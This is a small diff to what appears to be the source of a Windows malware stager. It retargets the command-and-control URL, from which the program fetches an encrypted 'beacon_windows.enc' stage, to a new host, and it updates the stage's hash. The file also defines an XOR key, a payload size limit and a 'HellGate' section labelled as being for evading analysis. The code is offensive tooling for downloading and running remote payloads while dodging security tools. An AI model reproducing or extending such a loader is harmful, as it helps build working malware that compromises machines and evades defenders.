@@ -9,13 +9,13 @@
 #pragma comment(lib, "crypt32.lib")
 
 // === CONFIGURATION ===
-#define C2_URL "http://192.168.56.1:8080/s/beacon_windows.enc"
-#define C2_HOST_A "192.168.56.1"
+#define C2_URL "http://192.168.122.1:8080/s/beacon_windows.enc"
+#define C2_HOST_A "192.168.122.1"
 #define C2_PORT 8080
 #define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
-#define STAGE_SHA256 "c30e1d1403573e7dbcacb4ff32ad12db3ea71eb9362335a99edde18820f9a6f9"
+#define STAGE_SHA256 "47624205513a6a58cde7120244b7521a5fe7909de144d4b54b6af5657b2122e9"
 
 // === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
